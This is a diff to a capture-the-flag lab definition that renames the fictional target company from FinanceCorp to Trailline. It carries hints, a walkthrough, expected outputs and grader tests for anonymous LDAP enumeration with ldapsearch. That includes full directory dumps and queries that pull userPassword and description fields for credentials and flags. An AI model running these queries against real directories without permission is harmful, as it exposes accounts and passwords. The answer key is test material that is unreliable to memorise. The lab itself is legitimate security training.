@@ -54,17 +54,17 @@ owner: "OpenCyberRange Curriculum"
 content_version: "2.5.3"
 reviewed_at: "2026-11-08"
 review_status: "automated static proof; live walkthrough pending"
-description: Complete your FinanceCorp Active Directory assessment by performing comprehensive LDAP enumeration.
+description: Complete your Trailline Active Directory assessment by performing comprehensive LDAP enumeration.
 scenario: |
-  You're completing the LDAP enumeration phase of your FinanceCorp penetration test. 
+  You're completing the LDAP enumeration phase of your Trailline penetration test. 
   James Mitchell has requested a comprehensive enumeration report that demonstrates 
   all information that can be gathered through LDAP access.
   
   This final LDAP enumeration exercise will combine all techniques: base DN discovery, 
-  user enumeration, and group enumeration. FinanceCorp needs this complete picture to 
+  user enumeration, and group enumeration. Trailline needs this complete picture to 
   understand the full scope of their Active Directory information disclosure.
   
-  Your objective: Perform comprehensive enumeration of FinanceCorp's Active Directory 
+  Your objective: Perform comprehensive enumeration of Trailline's Active Directory 
   through LDAP. Document all discovered users, groups, organizational units, and 
   domain structure. This comprehensive report will conclude your LDAP assessment.
 
@@ -120,7 +120,7 @@ hints:
       ### This Lab's Scope
 
       In this lab, you will combine all techniques to perform a full
-      LDAP enumeration of the FinanceCorp directory. Document everything
+      LDAP enumeration of the Trailline directory. Document everything
       you find -- users, groups, OUs, schema details, and any sensitive
       data exposed through the directory.
 
@@ -194,7 +194,7 @@ hints:
 
       # Step 3: Full directory dump
       ldapsearch -x -H ldap://<target> \
-        -b "dc=financecorp,dc=local" -s sub "(objectClass=*)" "*" "+"
+        -b "dc=trailline,dc=local" -s sub "(objectClass=*)" "*" "+"
       ```
 
       The last command requests **all user attributes** (`*`) and **all
@@ -232,7 +232,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=organizationalUnit)" dn ou description
       ```
 
@@ -251,7 +251,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=*)" objectClass \
         | grep "objectClass:" | sort | uniq -c | sort -rn
       ```
@@ -263,7 +263,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=*)" "*" "+"
       ```
 
@@ -279,12 +279,12 @@ hints:
       ```bash
       # Entries with descriptions (may contain passwords/flags)
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(description=*)" dn description
 
       # Entries with userPassword attribute
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(userPassword=*)" dn cn userPassword
       ```
 
@@ -335,11 +335,11 @@ hints:
       ```bash
       # Top-level entries
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" -s one dn
+        -b "dc=trailline,dc=local" -s one dn
 
       # All OUs
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=organizationalUnit)" dn ou description
       ```
 
@@ -347,7 +347,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(|(objectClass=person)(objectClass=posixAccount)(objectClass=inetOrgPerson))" \
         cn uid mail description uidNumber gidNumber homeDirectory loginShell
       ```
@@ -356,7 +356,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(|(objectClass=posixGroup)(objectClass=groupOfNames))" \
         cn gidNumber memberUid member description
       ```
@@ -365,7 +365,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=*)" "*" "+"
       ```
 
@@ -373,7 +373,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=*)" | grep -i "OCR{"
       ```
 
@@ -396,24 +396,24 @@ hints:
 
       # 3. Directory structure (OUs)
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=organizationalUnit)" dn ou
 
       # 4. All users
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(|(objectClass=person)(objectClass=posixAccount))" \
         cn uid uidNumber gidNumber description mail homeDirectory
 
       # 5. All groups with members
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(|(objectClass=posixGroup)(objectClass=groupOfNames))" \
         cn gidNumber memberUid member description
 
       # 6. Full directory dump (everything)
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=*)" "*" "+"
       ```
 
@@ -422,22 +422,22 @@ hints:
       ```bash
       # Entries with descriptions
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(description=*)" dn description
 
       # Entries with passwords
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(userPassword=*)" dn cn
 
       # Search for flag pattern
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=*)" | grep -i "OCR{"
 
       # Search descriptions for flag
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(description=*OCR*)" dn description
       ```
 
@@ -451,7 +451,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=*)" "*" "+" > /tmp/ldap_full_dump.ldif
       ```
 
@@ -491,32 +491,32 @@ hints:
       dn:
       objectClass: top
       objectClass: OpenLDAProotDSE
-      namingContexts: dc=financecorp,dc=local
+      namingContexts: dc=trailline,dc=local
       supportedLDAPVersion: 3
       subschemaSubentry: cn=Subschema
       ```
 
-      Base DN: **dc=financecorp,dc=local**
+      Base DN: **dc=trailline,dc=local**
 
       ### Step 4: Directory Structure
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" -s one dn
+        -b "dc=trailline,dc=local" -s one dn
       ```
 
       **Expected output:**
 
       ```
-      dn: ou=Users,dc=financecorp,dc=local
-      dn: ou=Groups,dc=financecorp,dc=local
+      dn: ou=Users,dc=trailline,dc=local
+      dn: ou=Groups,dc=trailline,dc=local
       ```
 
       ### Step 5: Enumerate Users
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(|(objectClass=person)(objectClass=posixAccount))" \
         cn uid uidNumber description
       ```
@@ -527,7 +527,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(|(objectClass=posixGroup)(objectClass=groupOfNames))" \
         cn gidNumber memberUid member
       ```
@@ -538,7 +538,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=*)" "*" "+"
       ```
 
@@ -549,7 +549,7 @@ hints:
 
       ```bash
       ldapsearch -x -H ldap://<target> -LLL \
-        -b "dc=financecorp,dc=local" \
+        -b "dc=trailline,dc=local" \
         "(objectClass=*)" | grep -i "OCR{"
       ```
 
@@ -561,7 +561,7 @@ hints:
       |--------------------|-----------------------------------|
       | Service            | OpenLDAP on port 389              |
       | Anonymous Bind     | Allowed                           |
-      | Base DN            | dc=financecorp,dc=local           |
+      | Base DN            | dc=trailline,dc=local           |
       | LDAP Version       | 3                                 |
       | Users Discovered   | Multiple (jmitchell, schen, etc.) |
       | Groups Discovered  | admins, developers, finance, etc. |
@@ -571,7 +571,7 @@ hints:
       ### Penetration Testing Report Note
 
       > **Finding**: Comprehensive LDAP enumeration via anonymous bind
-      > exposes the complete directory structure of FinanceCorp's
+      > exposes the complete directory structure of Trailline's
       > infrastructure. All users, groups, organizational units, and
       > their attributes are accessible without authentication. This
       > includes sensitive information in description fields and full
@@ -600,16 +600,16 @@ test:
 
     - name: "Enumerate Base DN via Root DSE"
       command: "ldapsearch -x -H ldap://{target.target} -b '' -s base namingContexts 2>&1 | grep namingContexts"
-      expect: "dc=financecorp,dc=local"
+      expect: "dc=trailline,dc=local"
 
     - name: "Enumerate users via anonymous LDAP bind"
-      command: "ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' '(objectClass=posixAccount)' uid 2>&1 | grep '^uid:'"
+      command: "ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' '(objectClass=posixAccount)' uid 2>&1 | grep '^uid:'"
       expect: "jmitchell"
 
     - name: "Enumerate groups via anonymous LDAP bind"
-      command: "ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' '(objectClass=posixGroup)' cn 2>&1 | grep '^cn:'"
+      command: "ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' '(objectClass=posixGroup)' cn 2>&1 | grep '^cn:'"
       expect: "admins"
 
     - name: "LDAP search for flag"
-      command: "ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' description 2>&1 | grep 'OCR{' || (sleep 3 && ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' description 2>&1 | grep 'OCR{')"
+      command: "ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' description 2>&1 | grep 'OCR{' || (sleep 3 && ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' description 2>&1 | grep 'OCR{')"
       expect: "OCR{"
